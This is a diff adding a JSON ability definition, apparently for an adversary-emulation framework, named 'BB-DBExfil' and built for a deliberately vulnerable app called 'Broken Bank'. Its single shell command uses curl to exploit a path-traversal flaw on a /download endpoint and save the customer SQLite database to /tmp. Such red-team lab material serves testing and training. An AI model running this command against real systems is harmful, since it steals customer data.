@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "0893a83f-508a-4fd9-9b82-ccc9fca13035",
+    "tactic":  "collection",
+    "technique_name":  "Data from Local System",
+    "technique_id":  "T1005",
+    "name":  "BB-DBExfil",
+    "description":  "Download full SQLite customer database file via path traversal on /download endpoint [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s \"http://localhost:8888/download?file=instance/database.db\" -o /tmp/bank_customers.db \u0026\u0026 wc -c /tmp/bank_customers.db",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "collection"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
